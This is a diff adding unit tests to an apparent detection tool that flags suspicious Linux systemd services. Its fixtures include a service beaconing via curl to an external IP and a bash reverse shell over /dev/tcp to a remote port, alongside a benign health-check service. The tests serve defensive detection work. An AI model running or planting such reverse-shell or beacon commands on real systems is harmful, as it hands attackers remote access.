@@ -112,6 +112,28 @@ class BenignScript(unittest.TestCase):
         self.assertIn("external address", titles(g).lower())
 
 
+class SystemdService(unittest.TestCase):
+    def test_a_service_beaconing_to_an_external_address_is_flagged(self):
+        g = fuse({"Linux.Sys.Services": [
+            {"Name": "sysmon-agent.service", "ExecStart": "/usr/bin/curl -s --max-time 3 http://203.0.113.50:8080/beacon",
+             "Hostname": "lnx-01", "ClientId": "C.aaa"}]})
+        self.assertIn("beaconing to an external address", titles(g).lower())
+
+    def test_a_health_service_curling_an_internal_endpoint_is_not(self):
+        g = fuse({"Linux.Sys.Services": [
+            {"Name": "nginx-health.service", "ExecStart": "/usr/bin/curl -sf http://127.0.0.1:8080/healthz",
+             "Hostname": "lnx-01", "ClientId": "C.aaa"}]})
+        t = titles(g).lower()
+        self.assertNotIn("beaconing", t)
+        self.assertNotIn("suspicious systemd", t)
+
+    def test_a_reverse_shell_service_is_flagged(self):
+        g = fuse({"Linux.Sys.Services": [
+            {"Name": "x.service", "ExecStart": "/bin/bash -i >& /dev/tcp/198.51.100.9/4444 0>&1",
+             "Hostname": "lnx-01", "ClientId": "C.aaa"}]})
+        self.assertIn("systemd service", titles(g).lower())
+
+
 class RootKey(unittest.TestCase):
     def test_a_root_key_with_a_non_standard_comment_is_a_lead(self):
         g = fuse({"Linux.Ssh.AuthorizedKeys": [{"OSPath": "/root/.ssh/authorized_keys", "comment": "mail",
